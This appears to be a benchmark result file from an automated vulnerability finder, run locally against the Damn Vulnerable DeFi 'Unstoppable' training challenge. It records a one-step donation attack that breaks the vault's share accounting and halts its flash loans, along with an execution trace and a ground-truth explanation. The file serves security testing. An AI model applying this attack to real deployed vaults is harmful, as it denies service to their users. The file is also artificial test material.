@@ -1,0 +1,104 @@
+{
+  "case": "dvdf-unstoppable",
+  "suite": "development",
+  "description": "DVDF Unstoppable: ERC4626 vault trusts its live token balance",
+  "executed": true,
+  "detected": true,
+  "sequences_tried": 9,
+  "steps_executed": 21,
+  "elapsed_seconds": 0.1451,
+  "minimal_sequence": [
+    {
+      "index": 0,
+      "actor": "attacker",
+      "action": "transfer_in",
+      "params": {
+        "amount": 100000000000000000000
+      },
+      "target_contract": "dvdf-unstoppable",
+      "expected_effect": ""
+    }
+  ],
+  "minimal_len": 1,
+  "observed": {
+    "total_assets": 1000100000000000000000000,
+    "total_supply": 1000000000000000000000000
+  },
+  "verdict": "INDEPENDENTLY_VERIFIED",
+  "independently_verified": true,
+  "control_reproduced": false,
+  "invariant_ids": [
+    "INV-ACCOUNTING"
+  ],
+  "trace": [
+    {
+      "index": 0,
+      "actor": "attacker",
+      "operation": "transfer_in",
+      "params": {
+        "amount": 100000000000000000000
+      },
+      "provenance": "executed",
+      "transport": "evm",
+      "status": "ok",
+      "accepted": true,
+      "http_status": null,
+      "error": "",
+      "latency_ms": 0.792,
+      "before": {
+        "total_assets": 1000000000000000000000000,
+        "total_supply": 1000000000000000000000000
+      },
+      "after": {
+        "total_assets": 1000100000000000000000000,
+        "total_supply": 1000000000000000000000000
+      },
+      "violated": [
+        "INV-ACCOUNTING"
+      ],
+      "response": {
+        "tx": "0x9d97477cfd277c9ccc7a151acc9f1e39374b98081df75a353e2816b09c0b4848",
+        "gasUsed": "0x85a6"
+      }
+    }
+  ],
+  "adapter": {
+    "name": "dvdf-unstoppable",
+    "transport": "evm",
+    "scope": {
+      "asset": "dvdf-unstoppable",
+      "authorized": true,
+      "reference": "local-evm:blackheart/statespace/runtime/evm (vendored DVDF v4.1.0 / OpenZeppelin Ethernaut)",
+      "allowed_hosts": [
+        "127.0.0.1",
+        "::1"
+      ],
+      "allowed_ports": [],
+      "allow_process_exec": false,
+      "notes": "ephemeral local anvil node; external bytecode; no network, no real funds",
+      "extra_evidence": []
+    },
+    "budget": {
+      "max_operations": 200000,
+      "max_seconds": 300.0,
+      "max_operations_per_run": 64,
+      "operations_used": 35,
+      "seconds_used": 0.3056
+    },
+    "timeout": 30.0,
+    "loaded": true,
+    "meta": {
+      "node": "http://127.0.0.1:52537",
+      "contracts": {
+        "token": "0x8464135c8f25da09e49bc8782676a84730c318bc",
+        "vault": "0x71c95911e9a5d330f4d621842ec243ee1343292e"
+      },
+      "snapshot_id": "0x0"
+    }
+  },
+  "errors": [],
+  "ground_truth": "A direct DVT transfer (donation) to the vault makes totalAssets() exceed convertToShares(totalSupply); the vault's flashLoan path then reverts on InvalidBalance and the monitor pauses the vault.",
+  "target": "Damn Vulnerable DeFi",
+  "repository": "https://github.com/tinchoabbate/damn-vulnerable-defi",
+  "commit": "64fddf9f96de2782f8868898d68673acb295119c"
+}
